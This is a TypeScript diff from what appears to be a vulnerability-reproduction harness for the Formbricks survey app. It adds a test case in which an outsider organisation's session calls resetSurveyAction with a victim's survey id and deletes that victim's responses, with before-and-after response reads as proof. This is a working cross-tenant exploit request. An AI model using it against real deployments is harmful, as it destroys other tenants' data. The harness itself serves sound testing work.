@@ -14,7 +14,7 @@
  */
 import type { FarmFields, UpperBoundRuntime } from './upper-bound-cases.ts'
 import { capture, citeExchanges, citeReproducer, send, seedValue } from './upper-bound-cases.ts'
-import type { JsonRecord } from './synth-llm/types.ts'
+import type { JsonRecord, SynthChainStep } from './synth-llm/types.ts'
 import { mintThenOutsider } from './upper-bound-fixture.ts'
 
 // ---------------------------------------------------------------------------------------------
@@ -37,16 +37,21 @@ const fbEnv = (step = 0): string => capture(step, 'data.environmentPermissions.0
 /** The draft survey's one open-text question; a response's `data` is keyed by question id (ZSurveyQuestionId). */
 const FB_QUESTION_ID = 'kovoUbNote'
 /**
- * Benign draft survey create (`ZSurveyCreateInputWithEnvironmentId`: `questions` / `blocks` must not both be empty, so
- * one optional `openText` question with an i18n `headline`); `name` echoes in every survey read.
+ * Benign survey create (`ZSurveyCreateInputWithEnvironmentId`: `questions` / `blocks` must not both be empty, so one
+ * optional `openText` question with an i18n `headline`); `name` echoes in every survey read. A `draft` survey is the
+ * neutral create recipe; the Server-Action reset differential seeds an `inProgress` survey so the management API can
+ * attach a real response the destructive action then deletes.
  */
-const fbCreateSurvey = (environmentId: string = fbEnv()) => ({
+const fbCreateSurvey = (
+  environmentId: string = fbEnv(),
+  status: 'draft' | 'inProgress' = 'draft',
+) => ({
   path: `${FB_V1}/surveys`,
   json: {
     environmentId,
-    name: 'kovo-ub-org-a-survey',
+    name: status === 'draft' ? 'kovo-ub-org-a-survey' : 'kovo-ub-org-a-live-survey',
     type: 'link',
-    status: 'draft',
+    status,
     questions: [
       {
         id: FB_QUESTION_ID,
@@ -184,52 +189,107 @@ export const FORMBRICKS_BASELINE_READ: FarmFields = {
     }),
 }
 
+/** Formbricks v1 management responses (victim-side seed + before/after state reads). */
+const FB_RESPONSES = `${FB_V1}/responses`
+/** `resetSurveyAction`'s environment-scoped Server Action route (`(analysis)/summary/page.tsx`). */
+const FB_SURVEY_SUMMARY = '/environments/:environmentId/surveys/:surveyId/summary'
+
+/** `http_send` with a raw body (a Next Server Action posts a JSON argument array, not a JSON-envelope object). */
+function sendRaw(
+  principalId: string,
+  method: string,
+  path: string,
+  body: string,
+  headers: Readonly<Record<string, string>>,
+): SynthChainStep {
+  const step = send(principalId, method, path, { headers })
+  return { ...step, args: { ...step.args, body } }
+}
+
 /**
- * `getSurveySummaryAction` (`(analysis)/actions.ts`, `authenticatedActionClient`): next-auth session cookie personas
- * (no `credentialHeader`; the persona's `x-api-key` extra header still authenticates the step-0 management read). The
- * Server Action id is build-generated (no static id in source), so it comes from the farm seed
- * (`next_actions.getSurveySummaryAction`); unseeded, the header is omitted and the call fails closed.
+ * CVE-2026-110620 (CWE-639), live-verified on the pinned twins (`4.8.7` :13002 vs `4.9.7` :13052):
+ * `resetSurveyAction` (`(analysis)/summary/actions.ts`, `authenticatedActionClient`) resets a survey by deleting its
+ * responses. 4.8.7 authorizes the caller-supplied `organizationId` / `projectId` and then deletes responses for the
+ * supplied `surveyId` with no tenant filter, so an org-B owner resetting an org-A survey id succeeds
+ * (`200 success:true`); 4.9.7 derives both ids from the survey and the same org-B session fails authorization
+ * (`200 success:false serverError`) — the clean twin's `0` FP bar.
+ *
+ * Personas are next-auth session cookies (no `credentialHeader`; the persona's `x-api-key` extra header still
+ * authenticates the management reads/seeds). The Server Action id is build-generated — 4.8.7 and 4.9.7 ship different
+ * `server-reference-manifest.json` ids — so it is resolved from the target's harvested manifest via the farm seed
+ * (`next_actions.resetSurveyAction`), never baked in. Unseeded, the header is omitted and the call fails closed. The
+ * outsider's own `organizationId` / `projectId` / `environmentId` are read from its `/api/v2/me` (both builds expose
+ * them), so the same turn script runs unchanged on `4.8.7` and `4.9.7`.
+ *
+ * Trace shape: victimBefore response list -> outsider `resetSurveyAction` -> victimAfter response list (the live
+ * state-deletion differential). The action is transported as a POST but is semantically a destructive mutation, so the
+ * kernel's write lane still owns the verdict (a POST-shaped read/mutation is never claimed as a read).
  */
-export const FORMBRICKS_SERVER_ACTION: FarmFields = {
+export const FORMBRICKS_RESET_SURVEY: FarmFields = {
   app: 'formbricks',
   oracleFamily: 'tenancy_canary',
   protocol: 'next-action',
-  mode: 'C',
-  summary: 'Outsider invokes a survey server action against a victim-environment survey id',
+  mode: 'A',
+  summary: 'Outsider resets an org-A survey through resetSurveyAction (CVE-2026-110620, CWE-639)',
   endpoints: [
     ['GET', FB_ME],
     ['POST', `${FB_V1}/surveys`],
-    ['GET', `${FB_V1}/surveys`],
-    ['POST', '/environments/:environmentId/surveys/:surveyId/summary'],
+    ['POST', FB_RESPONSES],
+    ['GET', FB_RESPONSES],
+    ['POST', FB_SURVEY_SUMMARY],
   ],
   turns: rt => {
-    const actionId = seedValue(rt, 'next_actions.getSurveySummaryAction', '')
-    // Victim survey create (`arm: 'setup'`): the entity factory learns the survey recipe (no `no_recipe`), and the
-    // reproducer's step-0 surveys list is never empty on a freshly reset org.
+    const actionId = seedValue(rt, 'next_actions.resetSurveyAction', '')
+    const victimEnv = fbEnv(0)
+    const victimSurvey = capture(1, 'data.id')
+    const victimResponses = () =>
+      send(rt.roles.victim, 'GET', FB_RESPONSES, {
+        query: { surveyId: victimSurvey, limit: '1' },
+      })
     return [
       send(rt.roles.victim, 'GET', fbVictimEnv.path),
       send(rt.roles.victim, 'POST', `${FB_V1}/surveys`, {
-        json: fbCreateSurvey(fbEnv(0)).json,
+        json: fbCreateSurvey(victimEnv, 'inProgress').json,
         arm: 'setup',
       }),
-      citeReproducer(
-        [
-          { principalId: rt.roles.victim, method: 'GET', path: `${FB_V1}/surveys` },
+      // Victim seed: one real response, so the reset is a state deletion with a before/after differential.
+      send(rt.roles.victim, 'POST', FB_RESPONSES, {
+        json: {
+          environmentId: victimEnv,
+          surveyId: victimSurvey,
+          finished: false,
+          data: { [FB_QUESTION_ID]: 'kovo upper-bound org A answer' },
+        },
+        arm: 'setup',
+      }),
+      victimResponses(),
+      // The outsider's own tenant ids: 4.8.7 authorizes against these caller-supplied values, 4.9.7 derives them
+      // from the victim survey id (so the same org-B session is refused before the delete).
+      send(rt.roles.outsider, 'GET', fbVictimEnv.path),
+      sendRaw(
+        rt.roles.outsider,
+        'POST',
+        `/environments/${capture(4, 'data.environmentPermissions.0.environmentId')}/surveys/${victimSurvey}/summary`,
+        JSON.stringify([
           {
-            principalId: rt.roles.outsider,
-            method: 'POST',
-            path: '/environments/{{step0.data.0.environmentId}}/surveys/{{step0.data.0.id}}/summary',
-            headers: {
-              accept: 'text/x-component',
-              'content-type': 'text/plain;charset=UTF-8',
-              ...(actionId ? { 'next-action': actionId } : {}),
-            },
-            // A Server Action fetch body is the JSON argument array (`[{ surveyId, filterCriteria? }]`).
-            body: JSON.stringify([{ surveyId: '{{step0.data.0.id}}' }]),
+            surveyId: victimSurvey,
+            organizationId: capture(4, 'data.organizationId'),
+            projectId: capture(4, 'data.environmentPermissions.0.projectId'),
           },
-        ],
+        ]),
+        {
+          accept: 'text/x-component',
+          'content-type': 'text/plain;charset=UTF-8',
+          ...(actionId ? { 'next-action': actionId } : {}),
+        },
+      ),
+      victimResponses(),
+      citeExchanges(
+        [0, 1, 2, 3, 5, 6],
+        5,
         'tenancy_canary',
-        'Cross-environment survey summary via server action',
+        'Cross-environment survey reset via server action (victim responses deleted)',
+        { entitySlot: 'surveyId' },
       ),
     ]
   },
